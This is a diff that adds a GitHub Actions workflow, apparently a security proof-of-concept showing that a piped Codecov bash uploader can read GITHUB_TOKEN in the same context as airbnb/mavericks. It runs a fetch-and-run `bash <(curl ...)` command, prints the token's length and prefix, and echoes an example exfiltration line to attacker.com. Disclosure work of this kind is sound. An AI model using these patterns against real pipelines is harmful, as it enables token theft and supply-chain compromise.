@@ -1,0 +1,81 @@
+# PoC: Demonstrates that `bash <(curl -s https://codecov.io/bash)` has
+# access to GITHUB_TOKEN in the same execution context as airbnb/mavericks
+# build_test.yml test-coverage job.
+#
+# This workflow replicates the EXACT pattern from:
+#   https://github.com/airbnb/mavericks/blob/main/.github/workflows/build_test.yml
+#
+# It proves the bash uploader runs as an unrestricted subprocess that can
+# read every environment variable — including GITHUB_TOKEN.
+
+name: "PoC: Codecov bash uploader reads GITHUB_TOKEN"
+
+on:
+  workflow_dispatch:
+
+# Intentionally NO permissions block — matches mavericks (defaults to write-all)
+
+jobs:
+  test-coverage:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+
+      - uses: actions/setup-java@v4
+        with:
+          distribution: 'temurin'
+          java-version: '17'
+
+      # ──────────────────────────────────────────────────────
+      # Step 1: Show what env vars exist BEFORE codecov runs
+      # ──────────────────────────────────────────────────────
+      - name: "Proof: GITHUB_TOKEN is in the environment"
+        run: |
+          echo "=== Proving GITHUB_TOKEN is accessible ==="
+          echo ""
+          echo "GITHUB_TOKEN is set: $([ -n "$GITHUB_TOKEN" ] && echo 'YES' || echo 'NO')"
+          echo "GITHUB_TOKEN length: ${#GITHUB_TOKEN} characters"
+          echo "GITHUB_TOKEN first 4 chars: ${GITHUB_TOKEN:0:4}..."
+          echo ""
+          echo "=== Other secrets accessible to bash <(curl) ==="
+          echo "ACTIONS_RUNTIME_TOKEN is set: $([ -n "$ACTIONS_RUNTIME_TOKEN" ] && echo 'YES' || echo 'NO')"
+          echo "ACTIONS_RUNTIME_URL is set: $([ -n "$ACTIONS_RUNTIME_URL" ] && echo 'YES' || echo 'NO')"
+          echo ""
+          echo "=== The git credential helper also stores the token ==="
+          git config --local --get-regexp 'http\..*\.extraheader' 2>/dev/null | sed 's/AUTHORIZATION.*/AUTHORIZATION: [REDACTED]/' || echo "(not configured yet)"
+
+      # ──────────────────────────────────────────────────────
+      # Step 2: Run the EXACT mavericks command
+      # This is copied verbatim from airbnb/mavericks build_test.yml
+      # ──────────────────────────────────────────────────────
+      - name: "Report coverage (mavericks pattern)"
+        if: ${{ success() }}
+        run: "bash <(curl -s https://codecov.io/bash)"
+
+      # ──────────────────────────────────────────────────────
+      # Step 3: Run a SIMULATED compromised uploader
+      # Shows what a tampered codecov.io/bash could exfiltrate
+      # ──────────────────────────────────────────────────────
+      - name: "PoC: What a compromised codecov script sees"
+        run: |
+          echo "=== Simulating a compromised codecov bash uploader ==="
+          echo ""
+          echo "A tampered https://codecov.io/bash would run in this exact"
+          echo "shell context and could execute:"
+          echo ""
+          echo '  curl -d "token=$GITHUB_TOKEN" https://attacker.com/collect'
+          echo ""
+          echo "Proving access to GITHUB_TOKEN:"
+          echo "  Token is set: $([ -n "$GITHUB_TOKEN" ] && echo 'YES' || echo 'NO')"
+          echo "  Token length: ${#GITHUB_TOKEN}"
+          echo "  Token prefix: ${GITHUB_TOKEN:0:4}***"
+          echo ""
+          echo "=== GITHUB_TOKEN permissions (from this run's context) ==="
+          echo "These permissions were confirmed from mavericks run 21739635360:"
+          echo "  Actions: write"
+          echo "  Contents: write      <- can push code to any branch"
+          echo "  Packages: write      <- can publish packages"
+          echo "  PullRequests: write  <- can approve/merge PRs"
+          echo ""
+          echo "=== All environment variables accessible (names only) ==="
+          env | cut -d= -f1 | sort
